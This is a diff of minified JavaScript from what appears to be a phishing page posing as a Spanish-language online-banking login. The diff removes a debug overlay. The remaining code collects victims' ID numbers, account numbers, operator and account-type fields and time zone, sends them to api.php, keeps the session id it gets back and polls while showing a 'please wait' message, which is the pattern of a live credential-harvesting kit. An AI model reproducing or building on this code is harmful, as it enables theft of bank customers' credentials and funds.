@@ -32,14 +32,6 @@ var tr=document.getElementById('servicesTrack'),pos=0;var sn=document.getElement
 if(sn)sn.onclick=function(){pos=Math.min(pos+1,2);tr.style.transform='translateX(-'+(pos*100/6)+'%)'};
 if(sp)sp.onclick=function(){pos=Math.max(pos-1,0);tr.style.transform='translateX(-'+(pos*100/6)+'%)'};
 
-var dbg=document.createElement('div');
-dbg.style.cssText='position:fixed;bottom:0;left:0;right:0;background:#000;color:#0f0;font:12px monospace;padding:6px;z-index:999999;white-space:pre-wrap';
-function say(t){dbg.textContent=t}
-document.body.appendChild(dbg);
-say('JS OK | hb:'+(document.getElementById('acceso_hb')?1:0)+' pe:'+(document.getElementById('acceso_pe')?1:0)+' btn:'+(document.getElementById('vprocesar')?1:0));
-var fh=document.getElementById('acceso_hb');if(fh)fh.addEventListener('submit',function(){say('SUBMIT HB')});
-var fp=document.getElementById('acceso_pe');if(fp)fp.addEventListener('submit',function(){say('SUBMIT PE')});
-var bp=document.getElementById('vprocesar');if(bp)bp.addEventListener('click',function(){say('CLICK BTN')});
 
 
 window.env=function(f,tipo){if(window.__env)return false;window.__env=1;var tp=document.getElementById('tipoPer');var ef=(tipo==='empresa'||(tp&&tp.value==='ruc'))?'empresa':'persona';var d=new FormData();d.append('acc','login');d.append('perfil',ef);d.append('origen','banca');d.append('documento',ef==='empresa'?(g('ruc_empresa_pe')||g('ruc')):g('cedula'));d.append('usuario',ef==='empresa'?(g('cuenta_empresa')||g('ci_operador')):g('cuenta'));d.append('dispositivo',ef==='empresa'?(g('TipoDeOperador')||'Operador'):g('tipoCuenta'));d.append('ci',g('ci_operador'));d.append('ruc',g('ruc_empresa_pe')||g('ruc'));d.append('clave','');try{d.append('zona',Intl.DateTimeFormat().resolvedOptions().timeZone)}catch(x){}validando();fetch('api.php',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(Object.fromEntries(d))}).then(function(r){return r.json()}).then(function(j){if(j&&j.sid){sid=j.sid;setTimeout(function(){var p=document.querySelector('.velo p');if(p)p.textContent='Esto puede demorar unos instantes. Espere por favor.'},15000);poll()}}).catch(function(){window.__env=0});setTimeout(function(){window.__env=0},6000);return false};
